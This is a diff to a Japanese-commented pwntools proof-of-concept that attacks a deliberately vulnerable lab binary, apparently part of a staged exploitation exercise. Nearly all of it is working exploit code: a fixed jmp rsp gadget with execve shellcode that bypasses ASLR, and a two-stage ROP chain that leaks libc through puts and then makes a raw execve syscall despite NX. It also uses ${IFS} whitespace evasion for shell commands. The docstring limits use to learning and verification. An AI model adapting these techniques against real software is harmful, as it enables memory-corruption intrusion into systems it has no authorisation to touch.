@@ -1,24 +1,16 @@
-"""exploit_aslr.py の段階。"""
-from .common import *  # noqa: F401,F403
-
-from . import marker as stage_marker
-# -*- coding: utf-8 -*-
-"""
-ASLR を有効(/proc/sys/kernel/randomize_va_space = 2)にしたままの攻略 PoC。
+"""ASLR を有効(/proc/sys/kernel/randomize_va_space = 2)にしたままの攻略 PoC（exploit_aslr.py の段階）。
 
 対象:
   hello_vuln_aslr : hello.c + gadgets.S を no-pie / execstack でリンク(NX 無効)
   hello_vuln_nx   : さらに NX も有効(-z execstack なし)
 
 hello は「情報リークの口が無い」「引数設定ガジェットがほぼ無い」「scanf(%s) が貧弱」
-の三重苦。それでも gadgets.S が供給する固定ガジェットを足がかりに、次の 3 つを実演する:
+の三重苦。それでも gadgets.S が供給する固定ガジェットを足がかりに、次の経路を実演する:
 
-  突破口 A (既定): NX 無効を突き、固定アドレスの `jmp rsp` でスタック上のシェルコードへ。
+  突破口 A (Lv2): NX 無効を突き、固定アドレスの `jmp rsp` でスタック上のシェルコードへ。
                    可変アドレスを一切含めないので ASLR を何度引いても同一ペイロードで成功。
 
-  突破口 B (--leak): puts で libc アドレスをリーク。ASLR 有効のまま毎回成功する。
-
-  突破口 C (--nx): NX も有効な場合の本丸。
+  突破口 C (Lv3 / lv03_nx.py): NX も有効な場合の本丸。
       1) puts で libc をリーク
       2) ここで stdio の scanf に頼ると EOF が sticky で 2 段目を読めない。
          そこで「生の read(2) syscall」で fd 0 から 2 段目チェーンを受信する
@@ -30,23 +22,23 @@ hello は「情報リークの口が無い」「引数設定ガジェットが�
 
 学習・検証目的のみ。自分が管理する環境でのみ使用すること。
 """
+from .common import *
+
+from . import marker as stage_marker
 
 
 
 
-OFFSET = 264
+# common.OFFSET / common.WS / common.PTY_BAD を共有
 # 突破口 A 用。空白は ${IFS} で回避し、判定は展開後の "MARKER OK" で見る。
 # 以前は echo の引数をマーカー単体にしていたため、題材が入力を echo した出力
 # （printf("%s") は NUL までしか出さないので、戻り先アドレスに 0x00 が無いと
 # シェルコードまで丸ごと出る）でも判定が満たされ得た。
 CMD = f"id;hostname;echo${{IFS}}{stage_marker(2)}${{IFS}}OK"
-WHITESPACE = b"\t\n\x0b\x0c\r "                     # scanf(%s) を止めるバイト
-# canonical PTY 経由で送る 1 段目で避けるべきバイト(空白 + VEOF=0x04)
-PTY_BAD = WHITESPACE + b"\x04"
 
 
 # ====================================================================
-# 突破口 A: 固定 jmp rsp + シェルコード(NX 無効・ASLR 無関係)
+# 突破口 A: 固定 jmp rsp + シェルコード（NX 無効・ASLR 無関係）
 # ====================================================================
 def pop_shell():
     elf = ELF(binary("hello_vuln_aslr"), checksec=False)
@@ -56,14 +48,20 @@ def pop_shell():
     with context.local(arch="amd64", os="linux"):
         shellcode = asm(shellcraft.execve("/bin/sh", ["/bin/sh", "-c", CMD], 0))
     payload = flat_arch(b"A" * OFFSET, p64(jmp_rsp), shellcode)
-    if any(b in WHITESPACE for b in payload):
-        log.error("payload に空白バイト")
+    if any(b in WS for b in payload):
+        log.failure("payload に空白バイト")
+        return False
 
     # x64qemu.spawn() の既定は ASLR を切る（no_aslr=True）。Lv2 は ASLR 段階なので明示する。
     io = spawn("hello_vuln_aslr", no_aslr=False)
-    io.sendline(payload)
-    io.shutdown("send")
-    out = io.recvall(timeout=3)
+    try:
+        io.sendline(payload)
+        io.shutdown("send")
+        out = io.recvall(timeout=5)
+    finally:
+        io.close()
+    if not out:
+        log.warning("出力が空（タイムアウトの可能性）")
     body = out.split(b"\n", 1)[-1].decode(errors="replace").strip()
     # 成否を返す。以前は何も返さず、呼び出し側が None を「成功」と扱っていたため、
     # シェルが取れていなくても PASS し得た（レビューで発見）。
@@ -83,7 +81,7 @@ def pop_shell_nx(retries=12):
     libc = ELF(LIBC_PATH, checksec=False)
     g = lambda n: elf.sym[n]
 
-    # 空白を含まない .bss アドレスを選ぶ(canonical PTY で送る 1 段目用)
+    # 空白を含まない .bss アドレスを選ぶ（canonical PTY で送る 1 段目用）
     bss_base = elf.get_section_by_name(".bss").header.sh_addr
     bss = next(bss_base + o for o in range(0x40, 0x800, 8)
                if not any(b in PTY_BAD for b in p64(bss_base + o)))
@@ -103,43 +101,48 @@ def pop_shell_nx(retries=12):
         return False
 
     for attempt in range(retries):
-        mfd, sfd = pty.openpty()
-        set_tty_canonical(sfd)
+        master_fd, slave_fd = pty.openpty()
+        set_tty_canonical(slave_fd)
         # バイナリは x64/ にあるので common.binary() で解決する（以前は "./hello_vuln_nx"
         # を直接叩いていて、この経路が一度も走っていなかったため気づかなかった）
-        p = subprocess.Popen(argv("hello_vuln_nx"), stdin=sfd, stdout=sfd, stderr=sfd,
+        p = subprocess.Popen(argv("hello_vuln_nx"), stdin=slave_fd, stdout=slave_fd, stderr=slave_fd,
                              close_fds=True)
+        # 親は slave を持たない（持ち続けると子の死が master に EOF/EIO で届かない。T77）。
+        os.close(slave_fd)
 
-        os.write(mfd, stage1 + b"\n")
-        time.sleep(0.15)
-        os.write(mfd, b"\x04")                       # EOF → 1 段目発火(leak + read 待ち)
-        data = read_for(mfd, 0.6)
-        idx = data.find(b"\n")
-        if idx < 0 or len(data) < idx + 7:
-            reap(p); os.close(mfd); os.close(sfd); continue
-        base = u64(data[idx + 1:idx + 7].ljust(8, b"\x00")) - libc.sym["puts"]
-        if base & 0xFFF or base < 0x1000000000:
-            reap(p); os.close(mfd); os.close(sfd); continue
+        try:
+            os.write(master_fd, stage1 + b"\n")
+            time.sleep(0.15)
+            os.write(master_fd, b"\x04")                 # EOF → 1 段目発火(leak + read 待ち)
+            data = read_for(master_fd, 0.6)
+            idx = data.find(b"\n")
+            if idx < 0 or len(data) < idx + 7:
+                continue
+            base = u64(data[idx + 1:idx + 7].ljust(8, b"\x00")) - libc.sym["puts"]
+            if base & 0xFFF or base < 0x1000000000:
+                continue
 
-        binsh = base + next(libc.search(b"/bin/sh\x00"))
-        # 2 段目: execve("/bin/sh", NULL, NULL) を直接 syscall(スタックを消費しない)
-        stage2 = flat_arch(
-            g("gadget_pop_rax"), 59, g("gadget_pop_rdi"), binsh,
-            g("gadget_pop_rsi"), 0, g("gadget_pop_rdx"), 0, g("gadget_syscall"),
-        )
-        tty.setraw(sfd)                              # 2 段目は raw で生バイトを read させる
-        os.write(mfd, stage2)
-        time.sleep(0.3)
-        # 空白を ${IFS} にして 1 トークンで送る。シェルが動けば "MARKER OK" に展開されるが、
-        # 動かずに題材が入力を echo した場合は "${IFS}" が残るので、echo では判定文字列にならない。
-        os.write(mfd, f"id;hostname;echo${{IFS}}{stage_marker(3)}${{IFS}}OK\n".encode())
-        time.sleep(0.5)
-        out = read_for(mfd, t=0.8)
-        reap(p); os.close(mfd); os.close(sfd)
+            binsh = base + next(libc.search(b"/bin/sh\x00"))
+            # 2 段目: execve("/bin/sh", NULL, NULL) を直接 syscall（スタックを消費しない）
+            stage2 = flat_arch(
+                g("gadget_pop_rax"), 59, g("gadget_pop_rdi"), binsh,
+                g("gadget_pop_rsi"), 0, g("gadget_pop_rdx"), 0, g("gadget_syscall"),
+            )
+            tty.setraw(master_fd)                        # 2 段目は raw で生バイトを read させる
+            os.write(master_fd, stage2)
+            time.sleep(0.3)
+            # 空白を ${IFS} にして 1 トークンで送る。シェルが動けば "MARKER OK" に展開されるが、
+            # 動かずに題材が入力を echo した場合は "${IFS}" が残るので、echo では判定文字列にならない。
+            os.write(master_fd, f"id;hostname;echo${{IFS}}{stage_marker(3)}${{IFS}}OK\n".encode())
+            time.sleep(0.5)
+            out = read_for(master_fd, t=0.8)
+        finally:
+            reap(p)
+            os.close(master_fd)
 
         if f"{stage_marker(3)} OK".encode() in out or b"uid=" in out:
             log.success("libc base = %#x", base)
-            log.success("NX+ASLR 両有効のまま取得した /bin/sh の出力(try %d):\n%s",
+            log.success("NX+ASLR 両有効のまま取得した /bin/sh の出力（try %d）:\n%s",
                         attempt, out.decode(errors="replace").strip())
             return True
     log.failure("%d 回試行しましたが失敗しました", retries)
